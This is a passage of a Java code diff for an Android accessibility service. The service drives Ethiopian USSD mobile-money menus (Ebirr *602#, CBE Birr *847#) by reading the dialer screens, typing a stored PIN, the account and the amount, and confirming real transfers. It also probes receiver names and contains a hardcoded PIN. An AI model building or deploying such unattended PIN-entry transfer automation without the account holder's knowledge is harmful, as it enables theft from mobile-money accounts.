@@ -74,6 +74,31 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
     private static volatile String pendingLocalBankId = "";
     private static volatile String pendingLocalBankMenuNum = "";
     private static volatile String pendingLocalBankNameHints = "";
+    private static volatile String pendingEbirrPin = "";
+    private static volatile int pendingEbirrBankNumber = 0;
+    private static volatile boolean pendingEbirrRealTransfer = false;
+    private static volatile String pendingEbirrAmount = "";
+    private static volatile String pendingEbirrComment = "";
+    private boolean ebirrPinSent = false;
+    private boolean ebirrConfirmYesSent = false;
+    private int ebirrBankPageAttempts = 0;
+    private int ebirrBeneficiaryAttempts = 0;
+    private static volatile boolean pendingRealCbeTransferActive = false;
+    private static volatile String pendingRealCbeMode = "cbe";
+    private static volatile String pendingRealCbeAccount = "";
+    private static volatile String pendingRealCbeAmount = "";
+    private static volatile String pendingRealCbePin = "";
+    private static volatile String pendingRealBankId = "";
+    private static volatile String pendingRealBankMenuNum = "";
+    private static volatile String pendingRealBankHints = "";
+    private boolean realCbeReplyPending = false;
+    private long realCbeReplyPendingAtMs = 0L;
+    private boolean realCbePinSent = false;
+    private int lastRealCbeStage = 0;
+    private long lastRealCbeReplyAtMs = 0L;
+    private String lastRealCbePageSig = "";
+    private int realOtherBankNextCount = 0;
+    private String realCbeResolvedName = "";
     private static final long LOCAL_USSD_TIMEOUT_MS = 180_000L;
     private static final int CANCEL_TAP_THRESHOLD = 9;
     private static final long CANCEL_TAP_WINDOW_MS = 1800L;
@@ -104,6 +129,21 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
         @Override
         public void run() {
             finishRemoteUssdNow("Completed");
+        }
+    };
+    private final Runnable realCbeRecheckRunnable = new Runnable() {
+        @Override
+        public void run() {
+            if (!MainActivity.isExpectingUssdResponse || isRemoteOwnerUssdActive || !pendingRealCbeTransferActive) {
+                return;
+            }
+            try {
+                AccessibilityNodeInfo root = getRootInActiveWindow();
+                if (root != null) {
+                    extractAndForward(root, "");
+                }
+            } catch (Throwable ignored) {
+            }
         }
     };
     private final Runnable mpesaPage2FallbackRunnable = new Runnable() {
@@ -149,7 +189,9 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
             if (!"*733#bank".equals(pendingLocalDialCode)
                 && !"*847#bank".equals(pendingLocalDialCode)
                 && !"*847#cbe".equals(pendingLocalDialCode)
-                && !"*847#phone".equals(pendingLocalDialCode)) {
+                && !"*847#phone".equals(pendingLocalDialCode)
+                && !"*602#ebirr_p2p".equals(pendingLocalDialCode)
+                && !"*602#ebirr_bank".equals(pendingLocalDialCode)) {
                 return;
             }
             try {
@@ -290,6 +332,51 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
         pendingLocalBankNameHints = "Transfer to CBE Account";
     }
 
+    public static void setPendingLocalEbirrLookupMeta(
+        String dialCode,
+        String target,
+        String pin,
+        int bankNumber,
+        boolean realTransfer,
+        String amount,
+        String comment
+    ) {
+        pendingLocalDialCode = dialCode != null ? dialCode.trim() : "*602#ebirr_p2p";
+        pendingLocalTargetPhone = target != null ? target.trim() : "";
+        pendingLocalPhoneLookupPin = "696969";
+        pendingLocalBankAccount = "bank".equalsIgnoreCase(dialCode) || "*602#ebirr_bank".equals(dialCode)
+            ? (target != null ? target.trim() : "")
+            : "";
+        pendingLocalBankId = "ebirr";
+        pendingLocalBankMenuNum = bankNumber > 0 ? String.valueOf(bankNumber) : "";
+        pendingLocalBankNameHints = "";
+        pendingEbirrPin = pin != null ? pin.replaceAll("\\D", "").trim() : "";
+        pendingEbirrBankNumber = Math.max(0, bankNumber);
+        pendingEbirrRealTransfer = realTransfer;
+        pendingEbirrAmount = amount != null ? amount.trim() : "";
+        pendingEbirrComment = comment != null ? comment.trim() : "";
+    }
+
+    public static void setPendingRealCbeTransferMeta(
+        String mode,
+        String accountOrPhone,
+        String amount,
+        String pin,
+        String bankId,
+        String bankMenuNum,
+        String bankHints
+    ) {
+        pendingLocalDialCode = "*847#real";
+        pendingRealCbeMode = (mode != null && !mode.trim().isEmpty()) ? mode.trim().toLowerCase(Locale.US) : "cbe";
+        pendingRealCbeAccount = accountOrPhone != null ? accountOrPhone.trim() : "";
+        pendingRealCbeAmount = amount != null ? amount.trim() : "";
+        pendingRealCbePin = pin != null ? pin.replaceAll("\\D", "").trim() : "";
+        pendingRealBankId = bankId != null ? bankId.trim() : "";
+        pendingRealBankMenuNum = bankMenuNum != null ? bankMenuNum.trim() : "";
+        pendingRealBankHints = bankHints != null ? bankHints.trim() : "";
+        pendingRealCbeTransferActive = true;
+    }
+
     public static void clearPendingLocalUssdMeta() {
         pendingLocalDialCode = "";
         pendingLocalTargetPhone = "";
@@ -298,10 +385,35 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
         pendingLocalBankId = "";
         pendingLocalBankMenuNum = "";
         pendingLocalBankNameHints = "";
+        pendingEbirrPin = "";
+        pendingEbirrBankNumber = 0;
+        pendingEbirrRealTransfer = false;
+        pendingEbirrAmount = "";
+        pendingEbirrComment = "";
+        pendingRealCbeTransferActive = false;
+        pendingRealCbeMode = "cbe";
+        pendingRealCbeAccount = "";
+        pendingRealCbeAmount = "";
+        pendingRealCbePin = "";
+        pendingRealBankId = "";
+        pendingRealBankMenuNum = "";
+        pendingRealBankHints = "";
     }
 
     public void resetLocalUssdPaginationState() {
         localPhoneLookupPinSent = false;
+        ebirrPinSent = false;
+        ebirrConfirmYesSent = false;
+        ebirrBankPageAttempts = 0;
+        ebirrBeneficiaryAttempts = 0;
+        realCbeReplyPending = false;
+        realCbeReplyPendingAtMs = 0L;
+        realCbePinSent = false;
+        lastRealCbeStage = 0;
+        lastRealCbeReplyAtMs = 0L;
+        lastRealCbePageSig = "";
+        realOtherBankNextCount = 0;
+        realCbeResolvedName = "";
         pendingMpesaPartialName = "";
         hasSentMpesaNextPage = false;
         mpesaNextSentAtMs = 0L;
@@ -326,6 +438,7 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
         mainHandler.removeCallbacks(telebirrRecheckRunnable);
         mainHandler.removeCallbacks(bankRecheckRunnable);
         mainHandler.removeCallbacks(walletMpesaRecheckRunnable);
+        mainHandler.removeCallbacks(realCbeRecheckRunnable);
     }
 
     public static synchronized void setTransferSnapshot(
@@ -515,7 +628,7 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
                 return;
             }
         }
-        long minCaptureIntervalMs = (!isRemoteOwnerUssdActive && (pendingLocalDialCode.startsWith("*127") || "*733#bank".equals(pendingLocalDialCode) || "*847#bank".equals(pendingLocalDialCode) || "*847#cbe".equals(pendingLocalDialCode) || "*847#phone".equals(pendingLocalDialCode) || "*733#wallet".equals(pendingLocalDialCode))) ? 180L : 750L;
+        long minCaptureIntervalMs = (!isRemoteOwnerUssdActive && (pendingLocalDialCode.startsWith("*127") || "*733#bank".equals(pendingLocalDialCode) || "*847#bank".equals(pendingLocalDialCode) || "*847#cbe".equals(pendingLocalDialCode) || "*847#phone".equals(pendingLocalDialCode) || "*847#real".equals(pendingLocalDialCode) || "*602#ebirr_p2p".equals(pendingLocalDialCode) || "*602#ebirr_bank".equals(pendingLocalDialCode) || "*733#wallet".equals(pendingLocalDialCode))) ? 180L : 750L;
         if (System.currentTimeMillis() - lastCapturedTime < minCaptureIntervalMs) {
             return;
         }
@@ -1586,12 +1699,655 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
         return true;
     }
 
+    private boolean handleEbirr602Flow(AccessibilityNodeInfo rootNode, String fullText) {
+        String lower = fullText.toLowerCase(Locale.US);
+        boolean isBankMode = "*602#ebirr_bank".equals(pendingLocalDialCode);
+        boolean isRunningBanner = lower.contains("ussd code running");
+        if (isRunningBanner) {
+            mainHandler.removeCallbacks(bankRecheckRunnable);
+            mainHandler.postDelayed(bankRecheckRunnable, 700L);
+            return true;
+        }
+        boolean hasInput = hasEditableNode(rootNode);
+        String pageSig = buildBankPageSignature(fullText);
+        long now = System.currentTimeMillis();
+        if (bankReplyPending && (now - bankReplyPendingAtMs) < 1100L) {
+            return true;
+        }
+
+        // Real transfer success
+        if (pendingEbirrRealTransfer && ebirrConfirmYesSent && lower.contains("successfully transferred")) {
+            finishLocalReceiverExtraction(rootNode, "__EBIRR_USSD_TX__:" + fullText.trim());
+            return true;
+        }
+
+        // Fatal errors
+        boolean isFatal = lower.contains("connection problem")
+            || lower.contains("invalid mmi")
+            || lower.contains("wrong pin")
+            || lower.contains("invalid pin")
+            || lower.contains("incorrect pin")
+            || lower.contains("balance is not sufficient")
+            || lower.contains("insufficient balance")
+            || lower.contains("thank you, goodbye")
+            || lower.contains("thank you,goodbye")
+            || lower.contains("not registered")
+            || lower.contains("failed");
+        boolean allowFirstBeneficiaryRetry = isBankMode
+            && (lower.contains("beneficiary account") || lower.contains("enter beneficiary"))
+            && ebirrBeneficiaryAttempts == 0;
+        if (isFatal && !allowFirstBeneficiaryRetry) {
+            String errMsg = extractCleanUssdError(fullText, "Ebirr *602# USSD error");
+            dismissCarrierDialog(rootNode);
+            finishLocalReceiverExtraction(rootNode, "__CBE_USSD_ERROR__:" + errMsg);
+            return true;
+        }
+
+        // Confirm screen
+        if (lower.contains("are you sure to transfer") || (lower.contains("charges:") && lower.contains("etb"))) {
+            String extractedName = "";
+            Matcher m = Pattern.compile("(?i)to\\s+([^\\(\\r\\n]+?)(?:\\s*\\(|\\s*,\\s*charges|\\?)").matcher(fullText);
+            if (m.find() && m.group(1) != null) {
+                extractedName = m.group(1).replaceAll("\\s+", " ").trim();
+            }
+            if (pendingEbirrRealTransfer) {
+                if (!ebirrConfirmYesSent && hasInput) {
+                    ebirrConfirmYesSent = true;
+                    sendBankStepReplyAsync(9, "1", pageSig, false);
+                }
+                return true;
+            }
+            boolean cancelled = clickButtonByLabels(rootNode, new String[]{"Cancel", "CANCEL", "ይቅር"});
+            if (!cancelled && hasInput) {
+                sendBankStepReplyAsync(9, "2", pageSig, false);
+            }
+            if (!extractedName.isEmpty() && !isInvalidUssdReceiverName(extractedName)) {
+                finishLocalReceiverExtraction(rootNode, extractedName);
+            } else {
+                finishLocalReceiverExtraction(rootNode, "__CBE_USSD_ERROR__:Could not read Ebirr receiver name");
+            }
+            return true;
+        }
+
+        if (!hasInput) {
+            return true;
+        }
+
+        String reply = "";
+        int stage = 0;
+        if (lower.contains("welcome to ebirr service") || (lower.contains("ebirr kaafi") && lower.contains("coopay"))) {
+            stage = 1;
+            reply = extractMenuOptionNumber(fullText, "ebirr\\s+kaafi", "1");
+        } else if (lower.contains("please enter your pin")
+            || (lower.contains("ebirr-kaafimf") && lower.contains("pin"))
+            || (lower.contains("enter pin") && !lower.contains("1."))) {
+            if (ebirrPinSent) {
+                dismissCarrierDialog(rootNode);
+                finishLocalReceiverExtraction(rootNode, "__CBE_USSD_ERROR__:Wrong Ebirr USSD PIN");
+                return true;
+            }
+            if (pendingEbirrPin.isEmpty()) {
+                dismissCarrierDialog(rootNode);
+                finishLocalReceiverExtraction(rootNode, "__CBE_USSD_ERROR__:Ebirr PIN not synced");
+                return true;
+            }
+            ebirrPinSent = true;
+            stage = 2;
+            reply = pendingEbirrPin;
+        } else if (lower.contains("send money")
+            && (lower.contains("show balance") || lower.contains("other bank") || lower.contains("airtime") || lower.contains("kaafimf"))) {
+            stage = 3;
+            reply = isBankMode
+                ? extractMenuOptionNumber(fullText, "kaafimf\\s+bank", "8")
+                : extractMenuOptionNumber(fullText, "send\\s+money", "2");
+        } else if (isBankMode && (lower.contains("ebirr to other banks") || (lower.contains("kaafimf bank") && lower.contains("ac2ac")))) {
+            stage = 4;
+            reply = extractMenuOptionNumber(fullText, "ebirr\\s+to\\s+other\\s+banks", "4");
+        } else if (isBankMode && lower.contains("please choose bank account")) {
+            if (pendingEbirrBankNumber > 0
+                && Pattern.compile("(?m)(?:^|\\s)" + pendingEbirrBankNumber + "\\s*\\.").matcher(fullText).find()) {
+                stage = 5;
+                reply = String.valueOf(pendingEbirrBankNumber);
+            } else if ((lower.contains("#. next") || lower.contains("#.next") || lower.contains("next")) && ebirrBankPageAttempts < 8) {
+                ebirrBankPageAttempts++;
+                stage = 5;
+                reply = "#";
+            } else {
+                dismissCarrierDialog(rootNode);
+                finishLocalReceiverExtraction(rootNode, "__CBE_USSD_ERROR__:Bank not found in *602# list");
+                return true;
+            }
+        } else if (isBankMode && (lower.contains("beneficiary account") || lower.contains("enter beneficiary"))) {
+            if (ebirrBeneficiaryAttempts >= 1) {
+                dismissCarrierDialog(rootNode);
+                finishLocalReceiverExtraction(rootNode, "__CBE_USSD_ERROR__:Invalid beneficiary account number");
+                return true;
+            }
+            ebirrBeneficiaryAttempts++;
+            stage = 6;
+            reply = pendingLocalBankAccount.isEmpty() ? pendingLocalTargetPhone : pendingLocalBankAccount;
+        } else if (lower.contains("please enter mobile") || lower.contains("enter mobile")) {
+            stage = 6;
+            reply = pendingLocalTargetPhone;
+        } else if (lower.contains("please enter amount") || lower.contains("enter amount")) {
+            stage = 7;
+            reply = (pendingEbirrRealTransfer && !pendingEbirrAmount.isEmpty())
+                ? pendingEbirrAmount
+                : (isBankMode ? "5" : "1");
+        } else if (isBankMode && (lower.contains("please comment") || lower.contains("enter comment"))) {
+            stage = 8;
+            reply = (pendingEbirrRealTransfer && !pendingEbirrComment.isEmpty())
+                ? pendingEbirrComment
+                : "check";
+        }
+
+        if (stage > 0 && !reply.isEmpty()) {
+            long elapsed = now - lastBankReplyAtMs;
+            boolean sameScreenRecent = pageSig.equals(lastBankPageSig) && elapsed < 2100L;
+            if (!sameScreenRecent) {
+                sendBankStepReplyAsync(stage, reply, pageSig, "#".equals(reply));
+            } else {
+                mainHandler.removeCallbacks(bankRecheckRunnable);
+                mainHandler.postDelayed(bankRecheckRunnable, 600L);
+            }
+        }
+        return true;
+    }
+
+    private static String parseDepositConfirmName(String fullText) {
+        if (fullText == null) return "";
+        String[] lines = fullText.split("\\r?\\n");
+        boolean sawDeposit = false;
+        for (String raw : lines) {
+            String line = raw != null ? raw.trim() : "";
+            if (line.isEmpty()) continue;
+            String lower = line.toLowerCase(Locale.US);
+            if (!sawDeposit) {
+                if (lower.contains("deposit amount") || lower.contains("transfer amount")) {
+                    sawDeposit = true;
+                }
+                continue;
+            }
+            if (lower.matches("^(?:0|1|2)\\s*[.):\\-]?\\s*(?:ok|yes|confirm|continue|cancel|abort|no|ቀጥል|አዎ|እሺ|አቋርጥ|ሰርዝ|አይ)$")
+                || lower.equals("phone")
+                || lower.equals("ussd")
+                || lower.equals("ok")
+                || lower.equals("cancel")
+                || lower.equals("send")
+                || lower.equals("reply")
+                || lower.equals("ላክ")
+                || lower.equals("ይቅር")
+                || line.matches("^[\\d.,\\s]+$")) {
+                continue;
+            }
+            String candidate = sanitizeAccountNamePrefix(line);
+            if (candidate.length() >= 2 && !isInvalidUssdReceiverName(candidate)) {
+                return candidate;
+            }
+        }
+        return "";
+    }
+
+    private void sendRealCbeStepReplyAsync(
+        final int stage,
+        final String replyText,
+        final String pageSig,
+        final boolean isPinStep,
+        final boolean isNextBankListPage
+    ) {
+        if (replyText == null || replyText.trim().isEmpty()) return;
+        final long startMs = System.currentTimeMillis();
+        if (realCbeReplyPending && (startMs - realCbeReplyPendingAtMs) < 1100L) {
+            return;
+        }
+        if (isPinStep && realCbePinSent) {
+            return;
+        }
+        final String cleanReply = replyText.trim();
+        try {
+            AccessibilityNodeInfo root = getRootInActiveWindow();
+            if (root == null) return;
+            AccessibilityNodeInfo input = findFirstEditableNode(root);
+            if (input == null) return;
+
+            input.performAction(AccessibilityNodeInfo.ACTION_FOCUS);
+            if (input.isClickable()) {
+                input.performAction(AccessibilityNodeInfo.ACTION_CLICK);
+            }
+            Bundle args = new Bundle();
+            args.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, cleanReply);
+            boolean setOk = input.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args);
+            if (!setOk) {
+                mainHandler.removeCallbacks(realCbeRecheckRunnable);
+                mainHandler.postDelayed(realCbeRecheckRunnable, 350L);
+                return;
+            }
+
+            realCbeReplyPending = true;
+            realCbeReplyPendingAtMs = startMs;
+            lastCapturedTime = startMs;
+
+            mainHandler.postDelayed(new Runnable() {
+                @Override
+                public void run() {
+                    try {
+                        if (!MainActivity.isExpectingUssdResponse || isRemoteOwnerUssdActive || !pendingRealCbeTransferActive) {
+                            realCbeReplyPending = false;
+                            return;
+                        }
+                        AccessibilityNodeInfo freshRoot = getRootInActiveWindow();
+                        if (freshRoot == null) {
+                            realCbeReplyPending = false;
+                            mainHandler.removeCallbacks(realCbeRecheckRunnable);
+                            mainHandler.postDelayed(realCbeRecheckRunnable, 450L);
+                            return;
+                        }
+                        AccessibilityNodeInfo freshInput = findFirstEditableNode(freshRoot);
+                        if (freshInput != null) {
+                            CharSequence curTxt = freshInput.getText();
+                            if (curTxt == null || !cleanReply.equals(curTxt.toString().trim())) {
+                                freshInput.performAction(AccessibilityNodeInfo.ACTION_FOCUS);
+                                Bundle retryArgs = new Bundle();
+                                retryArgs.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, cleanReply);
+                                freshInput.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, retryArgs);
+                            }
+                        }
+                        boolean clicked = clickButtonByLabels(
+                            freshRoot,
+                            new String[]{"Send", "SEND", "Reply", "REPLY", "OK", "Ok", "Submit", "Confirm", "Next", "NEXT", "ላክ", "እሺ"}
+                        );
+                        long doneMs = System.currentTimeMillis();
+                        realCbeReplyPending = false;
+                        if (clicked) {
+                            if (isPinStep) {
+                                realCbePinSent = true;
+                            }
+                            if (isNextBankListPage) {
+                                realOtherBankNextCount++;
+                            }
+                            lastRealCbeStage = stage;
+                            lastRealCbeReplyAtMs = doneMs;
+                            lastRealCbePageSig = pageSig != null ? pageSig : "";
+                            lastCapturedTime = doneMs;
+                            mainHandler.removeCallbacks(realCbeRecheckRunnable);
+                            mainHandler.postDelayed(realCbeRecheckRunnable, 1000L);
+                        } else {
+                            lastCapturedTime = 0L;
+                            mainHandler.removeCallbacks(realCbeRecheckRunnable);
+                            mainHandler.postDelayed(realCbeRecheckRunnable, 450L);
+                        }
+                    } catch (Throwable ignored) {
+                        realCbeReplyPending = false;
+                    }
+                }
+            }, 170L);
+        } catch (Throwable ignored) {
+            realCbeReplyPending = false;
+        }
+    }
+
+    private void finishRealCbeTransfer(
+        AccessibilityNodeInfo rootNode,
+        final boolean ok,
+        final String receiverName,
+        final String error
+    ) {
+        final String cleanName = receiverName != null ? receiverName.trim().replaceAll("\\s+", " ") : "";
+        final String cleanError = error != null ? error.trim() : "Real *847# transfer failed.";
+        dismissCarrierDialog(rootNode);
+        if (ok) {
+            finishLocalReceiverExtraction(rootNode, "__CBE_REAL_TX_OK__:" + cleanName);
+        } else {
+            finishLocalReceiverExtraction(rootNode, "__CBE_REAL_TX_ERR__:" + cleanError);
+        }
+    }
+
+    private void handleRealCbeTransferEvent(AccessibilityNodeInfo rootNode, String fullText) {
+        if (!MainActivity.isExpectingUssdResponse || !pendingRealCbeTransferActive || rootNode == null) {
+            return;
+        }
+        long now = System.currentTimeMillis();
+        if (realCbeReplyPending && (now - realCbeReplyPendingAtMs) < 1100L) {
+            return;
+        }
+        String lowerText = fullText != null ? fullText.toLowerCase(Locale.US) : "";
+        boolean hasInput = hasEditableNode(rootNode);
+
+        if (!hasInput) {
+            boolean isSuccessBanner =
+                fullText.contains("እየተስተናገደ")
+                || fullText.contains("ማረጋገጫ መልዕክት")
+                || fullText.contains("በሂደት ላይ")
+                || fullText.contains("ተሳክቷል")
+                || fullText.contains("ተላልፏል")
+                || lowerText.contains("being processed")
+                || lowerText.contains("request is being processed")
+                || lowerText.contains("confirmation message")
+                || lowerText.contains("wait for cbe birr")
+                || (realCbePinSent && (lowerText.contains("thank you")
+                    || lowerText.contains("success")
+                    || lowerText.contains("completed")
+                    || lowerText.contains("receive sms")
+                    || lowerText.contains("receive an sms")
+                    || lowerText.contains("been submitted")
+                    || lowerText.contains("will notify")
+                    || fullText.contains("ይደርስዎታል")
+                    || fullText.contains("እናመሰግናለን")));
+            if (isSuccessBanner) {
+                finishRealCbeTransfer(rootNode, true, realCbeResolvedName, "");
+                return;
+            }
+
+            String cleanedCheck = extractCleanUssdError(fullText, "Real CBE transfer failed.");
+            boolean isRunningBanner = lowerText.contains("ussd code running")
+                || lowerText.contains("running ussd")
+                || lowerText.contains("ussd running")
+                || lowerText.contains("running code")
+                || lowerText.contains("please wait")
+                || lowerText.contains("connecting")
+                || lowerText.contains("sending")
+                || (!realCbePinSent && lowerText.contains("processing"))
+                || fullText.contains("በማሄድ ላይ")
+                || fullText.contains("በማስኬድ ላይ")
+                || fullText.contains("በመጫን ላይ")
+                || fullText.contains("ይጠብቁ");
+            if (isRunningBanner) {
+                mainHandler.removeCallbacks(realCbeRecheckRunnable);
+                mainHandler.postDelayed(realCbeRecheckRunnable, 800L);
+                return;
+            }
+
+            boolean isErrorKeyword =
+                lowerText.contains("invalid")
+                || lowerText.contains("incorrect")
+                || lowerText.contains("wrong")
+                || lowerText.contains("insufficient")
+                || lowerText.contains("not enough")
+                || lowerText.contains("low balance")
+                || lowerText.contains("balance is not")
+                || lowerText.contains("exceed")
+                || lowerText.contains("limit")
+                || lowerText.contains("failed")
+                || lowerText.contains("unable")
+                || lowerText.contains("connection problem")
+                || lowerText.contains("unknown application")
+                || lowerText.contains("mmi")
+                || lowerText.contains("system busy")
+                || lowerText.contains("blocked")
+                || lowerText.contains("locked")
+                || lowerText.contains("try again")
+                || fullText.contains("ይቅርታ")
+                || fullText.contains("ስህተት")
+                || fullText.contains("በቂ")
+                || fullText.contains("የተሳሳተ")
+                || fullText.contains("ትክክል አይደለም")
+                || fullText.contains("ያልተሳካ")
+                || fullText.contains("አልተሳካም")
+                || fullText.contains("አልተቻለም")
+                || fullText.contains("ደግመው ይሞክሩ")
+                || fullText.contains("ተቆልፏል");
+            boolean hasOkDismissBtn = findButtonByLabelsRecursive(
+                rootNode,
+                new String[]{"OK", "Ok", "ok", "Dismiss", "Close", "እሺ", "ዝጋ"}
+            ) != null;
+            if (isErrorKeyword || (hasOkDismissBtn && (now - lastRealCbeReplyAtMs) >= 400L && cleanedCheck.length() > 3)) {
+                finishRealCbeTransfer(rootNode, false, realCbeResolvedName, cleanedCheck);
+            } else {
+                mainHandler.removeCallbacks(realCbeRecheckRunnable);
+                mainHandler.postDelayed(realCbeRecheckRunnable, 800L);
+            }
+            return;
+        }
+
+        int stage = 0;
+        String reply = "";
+        boolean isPinStep = false;
+        boolean isNextBankListPage = false;
+        boolean isPhoneMode = "phone".equals(pendingRealCbeMode);
+        boolean isOtherBankMode = "otherbank".equals(pendingRealCbeMode) || "bank".equals(pendingRealCbeMode);
+        String normalizedPageSig = fullText != null ? fullText.replaceAll("\\s+", " ").trim() : "";
+        String pageSig = isOtherBankMode
+            ? buildBankPageSignature(fullText)
+            : (normalizedPageSig.length() > 240 ? normalizedPageSig.substring(0, 240) : normalizedPageSig);
+        boolean hasConfirmMenu = Pattern.compile(
+            "(?is)(?:^|\\r?\\n|\\s)(?:1\\s*[.):\\-]?\\s*(?:ok|yes|confirm|continue|ቀጥል|አዎ|እሺ)|0\\s*[.):\\-]?\\s*(?:cancel|abort|አቋርጥ|ሰርዝ)|2\\s*[.):\\-]?\\s*(?:cancel|no|ሰርዝ|አይ))"
+        ).matcher(fullText).find();
+        boolean hasMultiOptionMenu = Pattern.compile("(?m)^\\s*1(?:\\s*[.):\\-]\\s*|\\s+)[A-Za-z\\u1200-\\u137F]").matcher(fullText).find()
+            && Pattern.compile("(?m)^\\s*2(?:\\s*[.):\\-]\\s*|\\s+)(?!cancel\\b|no\\b|ሰርዝ|አይ)[A-Za-z\\u1200-\\u137F]", Pattern.CASE_INSENSITIVE).matcher(fullText).find();
+        boolean hasAmountCue = lowerText.contains("deposit amount")
+            || lowerText.contains("transfer amount")
+            || lowerText.contains("amount to be transfer")
+            || Pattern.compile("(?i)\\bamount\\b").matcher(lowerText).find()
+            || Pattern.compile("(?i)\\b(?:birr|etb)\\b").matcher(lowerText).find()
+            || fullText.contains("የሚላከው መጠን")
+            || fullText.contains("የብር መጠን")
+            || fullText.contains("የገንዘብ መጠን")
+            || fullText.contains("መጠን");
+
+        if ((lowerText.contains("enter pin")
+                || lowerText.contains("enter your pin")
+                || lowerText.contains("cbebirr pin")
+                || (Pattern.compile("(?i)\\bpin\\b").matcher(lowerText).find()
+                    && !lowerText.contains("deposit")
+                    && !lowerText.contains("accountname")
+                    && !lowerText.contains("account name"))
+                || fullText.contains("የሚስጥር ቁጥር")
+                || fullText.contains("ሚስጥር ቁጥር")
+                || fullText.contains("ፒን"))
+            && !hasMultiOptionMenu
+            && !hasConfirmMenu) {
+            if (realCbePinSent) {
+                finishRealCbeTransfer(rootNode, false, realCbeResolvedName, "CBEBirr USSD requested PIN again (possible incorrect PIN).");
+                return;
+            }
+            stage = 7;
+            reply = pendingRealCbePin;
+            isPinStep = true;
+        } else if (hasConfirmMenu
+            && (hasAmountCue
+                || (isPhoneMode && (fullText.contains("ገንዘብ ለመላክ ያረጋግጡ") || fullText.contains("ያረጋግጡ") || lowerText.contains("confirm"))))) {
+            String parsedName = parseAccountName(fullText);
+            if ((parsedName == null || parsedName.trim().isEmpty()) && !isPhoneMode && !isOtherBankMode) {
+                parsedName = parseDepositConfirmName(fullText);
+            }
+            if (parsedName != null && !parsedName.trim().isEmpty()) {
+                realCbeResolvedName = parsedName.trim().replaceAll("\\s+", " ");
+            }
+            stage = 6;
+            reply = extractMenuOptionNumber(fullText, "(?:ቀጥል|OK|Yes|Continue|Confirm|አዎ|እሺ)", "1");
+        } else if (isOtherBankMode
+            && (hasAmountCue
+                || lowerText.contains("enter amount")
+                || lowerText.contains("enter the amount")
+                || fullText.contains("መጠን ያስገቡ")
+                || fullText.contains("ብር ያስገቡ"))
+            && !hasMultiOptionMenu
+            && !hasConfirmMenu) {
+            String parsedName = parseAccountName(fullText);
+            if (parsedName != null && !parsedName.trim().isEmpty()) {
+                realCbeResolvedName = parsedName.trim().replaceAll("\\s+", " ");
+            }
+            stage = 5;
+            reply = pendingRealCbeAmount;
+        } else if (!isOtherBankMode
+            && (lowerText.contains("enter amount")
+                || lowerText.contains("enter the amount")
+                || hasAmountCue
+                || fullText.contains("መጠን ያስገቡ")
+                || fullText.contains("ብር ያስገቡ"))
+            && !hasMultiOptionMenu
+            && !hasConfirmMenu
+            && !lowerText.contains("accountname")
+            && !lowerText.contains("account name")
+            && !fullText.contains("የሂሳብ ባለቤት")
+            && !fullText.contains("የሒሳብ ባለቤት")) {
+            stage = 5;
+            reply = pendingRealCbeAmount;
+        } else if (isOtherBankMode
+            && !hasMultiOptionMenu
+            && !hasConfirmMenu
+            && !lowerText.contains("transfering to")
+            && !lowerText.contains("transferring to")
+            && !is847BankListScreen(fullText, lowerText, pendingRealBankHints)
+            && (lowerText.contains("receiver's account")
+                || lowerText.contains("receivers account")
+                || lowerText.contains("account number")
+                || Pattern.compile("(?i)\\baccount\\b").matcher(lowerText).find()
+                || fullText.contains("ሒሳብ ቁጥር")
+                || fullText.contains("ሂሳብ ቁጥር")
+                || fullText.contains("የአካውንት ቁጥር")
+                || fullText.contains("አካውንት ቁጥር")
+                || fullText.contains("አካውንት")
+                || fullText.contains("ሒሳብ")
+                || fullText.contains("ሂሳብ"))) {
+            stage = 4;
+            reply = pendingRealCbeAccount;
+        } else if (isOtherBankMode && is847BankListScreen(fullText, lowerText, pendingRealBankHints)) {
+            stage = 3;
+            String foundBankOpt = find847BankOptionOnScreen(
+                fullText,
+                pendingRealBankHints,
+                pendingRealBankMenuNum
+            );
+            if (!foundBankOpt.isEmpty()) {
+                reply = foundBankOpt;
+            } else {
+                String nextOpt = find847NextOptionNumber(fullText);
+                if (!nextOpt.isEmpty() && realOtherBankNextCount < 8) {
+                    reply = nextOpt;
+                    isNextBankListPage = true;
+                } else {
+                    finishRealCbeTransfer(rootNode, false, "", "Target bank not found in *847# list.");
+                    return;
+                }
+            }
+        } else if (!isPhoneMode
+            && !isOtherBankMode
+            && (lowerText.contains("accountname")
+                || lowerText.contains("account name")
+                || fullText.contains("የሂሳብ ባለቤት")
+                || fullText.contains("የሒሳብ ባለቤት")
+                || ((lowerText.contains("bank account") || lowerText.contains("name") || fullText.contains("ስም")) && hasConfirmMenu))) {
+            String parsedName = parseAccountName(fullText);
+            if (parsedName != null && !parsedName.trim().isEmpty()) {
+                realCbeResolvedName = parsedName.trim().replaceAll("\\s+", " ");
+            }
+            stage = 4;
+            reply = extractMenuOptionNumber(fullText, "(?:ቀጥል|OK|Yes|Continue|Confirm|አዎ|እሺ)", "1");
+        } else if (isPhoneMode
+            && (fullText.contains("የተቀባዩን ስልክ ቁጥር")
+                || fullText.contains("የተቀባይ ስልክ")
+                || fullText.contains("ስልክ ቁጥር")
+                || fullText.contains("ሞባይል ቁጥር")
+                || lowerText.contains("phone number")
+                || lowerText.contains("mobile number")
+                || lowerText.contains("receiver"))
+            && !hasMultiOptionMenu
+            && !hasConfirmMenu) {
+            stage = 3;
+            reply = pendingRealCbeAccount;
+        } else if (!isPhoneMode
+            && !isOtherBankMode
+            && (lowerText.contains("enter cbe bank account")
+                || lowerText.contains("cbe bank account")
+                || lowerText.contains("receiver's account")
+                || lowerText.contains("receivers account")
+                || lowerText.contains("account number")
+                || Pattern.compile("(?i)\\baccount\\b").matcher(lowerText).find()
+                || fullText.contains("ሒሳብ ቁጥር")
+                || fullText.contains("ሂሳብ ቁጥር")
+                || fullText.contains("የአካውንት ቁጥር")
+                || fullText.contains("አካውንት ቁጥር")
+                || fullText.contains("አካውንት")
+                || fullText.contains("ሒሳብ")
